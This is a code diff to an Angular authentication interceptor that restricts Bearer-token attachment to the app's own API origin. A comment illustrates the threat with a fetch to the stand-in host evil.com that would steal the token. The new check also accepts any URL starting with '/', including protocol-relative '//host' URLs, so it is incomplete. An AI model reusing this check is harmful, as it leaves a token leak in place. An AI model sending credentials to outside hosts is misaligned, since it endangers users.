@@ -56,6 +56,7 @@ import {
 import { Observable } from 'rxjs';
 import { tap } from 'rxjs/operators';
 import { AuthService } from '../services/auth.service';
+import { environment } from '../../environments/environment';
 
 /**
  * @Injectable() without providedIn — same reason as LoggingInterceptor:
@@ -67,17 +68,20 @@ export class AuthInterceptor implements HttpInterceptor {
   constructor(private authService: AuthService) {}
 
   intercept(req: HttpRequest<unknown>, next: HttpHandler): Observable<HttpEvent<unknown>> {
-    // ─── PATTERN 1: Token Attachment (Q123) ───
-    // Read the token from AuthService. If the user is logged in, clone the
-    // request with an Authorization header. If not, pass the original request.
+    // ─── SECURITY: Restrict token attachment to trusted API origins ───
+    // Only attach Bearer token to requests targeting our own API.
+    // This prevents token leakage to third-party domains (OWASP A07).
     //
-    // PATTERN 4 (Conditional skip): Don't attach tokens to auth endpoints
-    // (login, register) — those endpoints don't require authentication and
-    // sending a token to them is unnecessary/confusing.
+    // Example — why this matters:
+    //   fetch('https://evil.com/steal')  // WITHOUT origin check → sends OUR token!
+    //   fetch('/api/orders')             // WITH origin check → token attached ✓
+    const isOwnApi = req.url.startsWith(environment.apiUrl)
+      || req.url.startsWith('/');
+
     const token = this.authService.getToken();
     const isAuthEndpoint = req.url.includes('/auth/login') || req.url.includes('/auth/register');
 
-    const authReq = (token && !isAuthEndpoint)
+    const authReq = (token && !isAuthEndpoint && isOwnApi)
       ? req.clone({
           // setHeaders merges with existing headers (doesn't replace them).
           // The original request is UNTOUCHED — clone creates a new HttpRequest.
